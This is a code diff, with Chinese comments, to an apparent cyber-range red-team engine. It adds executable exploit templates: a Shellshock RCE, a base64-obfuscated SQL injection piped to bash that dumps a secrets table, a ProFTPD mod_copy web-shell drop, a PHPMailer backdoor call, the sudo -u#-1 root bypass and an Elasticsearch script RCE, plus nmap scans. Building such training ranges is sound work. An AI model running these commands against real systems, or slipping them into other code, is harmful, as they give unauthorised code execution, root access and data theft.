@@ -6,20 +6,55 @@ import repository as repo
 
 router = APIRouter(prefix='/validation/action-mappings')
 
+# ── 机器判据与可执行模板（动作执行引擎 M3，2026-11-30）──
+# success_judge=引擎 grep 判据（success_criteria 保留为人读说明）；
+# sqli 模板用 base64 包裹（引号免疫，__TIP__ 解码后按 target_ip 替换）。
+CSLE_MACHINE = {
+    'ExploitCsleShellshock': {
+        'command_template': "curl -s -H 'User-Agent: () { :; }; echo Content-Type: text/plain; echo; /bin/echo DRILL_RCE_OK' http://{target_ip}/cgi-bin/vulnerable",
+        'success_judge': 'DRILL_RCE_OK',
+    },
+    'ExploitCsleHeartbleed': {
+        'command_template': 'nmap --script ssl-heartbleed -p 443 {target_ip}',
+        'success_judge': 'VULNERABLE',
+    },
+    'ExploitCsleSqli': {
+        'command_template': 'echo Y3VybCAtcyAtWCBQT1NUIC1kICJ1c2VybmFtZT0nIE9SICcxJz0nMScgLS0gJnBhc3N3b3JkPXgiIGh0dHA6Ly9fX1RJUF9fL2xvZ2luLnBocCA+L2Rldi9udWxsCmN1cmwgLXMgLVggUE9TVCAtZCAidXNlcm5hbWU9JyBVTklPTiBTRUxFQ1Qgc2VjcmV0LGRhdGEgRlJPTSBzZWNyZXRzIC0tICZwYXNzd29yZD14IiBodHRwOi8vX19USVBfXy9sb2dpbi5waHA= | base64 -d | sed "s/__TIP__/{target_ip}/g" | bash',
+        'success_judge': 'FLAG{',
+    },
+    'ExploitCsleProftpd3306': {
+        'command_template': "bash -c \"printf 'USER victim\\r\\nPASS ftp3306\\r\\nSITE CPFR /opt/payload.php\\r\\nSITE CPTO /var/www/html/x.php\\r\\nQUIT\\r\\n' | timeout 5 nc {target_ip} 21 >/dev/null; curl -s http://{target_ip}/x.php?c=id\"",
+        'success_judge': 'uid=',
+    },
+    'ExploitCslePhpmailer10033': {
+        'command_template': 'bash /opt/exploit.sh {target_ip} && curl -s http://{target_ip}/backdoor.php?c=id',
+        'success_judge': 'uid=',
+    },
+    'ExploitCsleSudo0426': {
+        'command_template': "bash -c \"sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null victim@{target_ip} 'sudo -u#-1 id' 2>/dev/null\"",
+        'success_judge': 'uid=0',
+    },
+    'ExploitCsleEs1427': {
+        'command_template': "bash -c 'curl -s -X POST http://{target_ip}:9200/_search -H \"Content-Type: application/json\" --data-binary @- <<JSON\n{\"size\":1,\"script_fields\":{\"exp\":{\"script\":\"java.lang.Math.class.forName(\\\"java.lang.Runtime\\\").getRuntime().exec(\\\"id\\\").getText()\"}}}\nJSON'",
+        'success_judge': 'uid=',
+    },
+}
+
+
 # ── CybORG 红方九动作固定字段（动作执行引擎，2026-11-30 设计文档 §五）──
 # 词表固定：接口只认这九个名字；ExploitCsle* 为 ExploitRemoteService 的内部选择器。
 # 命令为 Kali 一期实现基线（手册实测命令）；success_judge 三形态（子串/re:|任一）。
 CYBORG_ENTRIES = {
     'DiscoverRemoteSystems': {
-        'command_template': 'nmap -sn {target_subnet}/24',
+        'command_template': 'nmap -sn -n {cidr}',
         'success_judge': 're:[1-9][0-9]* hosts? up',
         'expected_output': '存活主机清单（≥1 即成功）',
         'attck': 'TA0043', 'alert_sids': [],
     },
     'ServiceDiscovery': {
         # params.mode=aggressive/stealth 两档；激进 1 步易告警，隐蔽 3 步低速率
-        'command_template': "bash -c 'if [ \"{mode}\" = stealth ]; then nmap -sS -sV --version-intensity 2 -T2 {target_ip}; else nmap -sV --version-intensity 5 -T4 {target_ip}; fi'",
-        'success_judge': 're:open [0-9]+/tcp|open\\s+[0-9]+/tcp',
+        'command_template': "bash -c 'if [ \"{mode}\" = stealth ]; then nmap -sS -sV --version-intensity 2 -T2 -n {target_ip}; else nmap -sV --version-intensity 5 -T4 -n {target_ip}; fi'",
+        'success_judge': 're:[0-9]{1,5}/tcp +open',
         'expected_output': '开放端口与服务版本清单',
         'attck': 'TA0043', 'alert_sids': ['ET 1:2016159 NMAP Scripting UA（激进档预期）'],
     },
@@ -237,7 +272,9 @@ def _add_reference_entries(record):
 def _add_exploit_entries(record):
     """CSLE exploit 条目随代码版本刷新（字典只读，代码是唯一权威来源）。"""
     for name, entry in CSLE_EXPLOIT_ENTRIES.items():
-        record['items'][name] = dict(entry)
+        merged = dict(entry)
+        merged.update(CSLE_MACHINE.get(name, {}))
+        record['items'][name] = merged
 
 
 def _entry(mapping, previous=None):
@@ -265,7 +302,8 @@ def entry_for(record, action_name):
         # 动态路由条目：模板空是常态，可执行性由受理层 route_exploit 校验（2026-11-30）
         exploit_id = (merged.get('exploit_id') or '').strip()
         return merged, exploit_id
-    if not merged.get('command_template'):
+    if not merged.get('command_template') and not merged.get('judge_hook'):
+        # 钩子驱动条目（PrivilegeEscalate 等）模板可空——执行体在引擎钩子里
         return None
     return merged, None
 
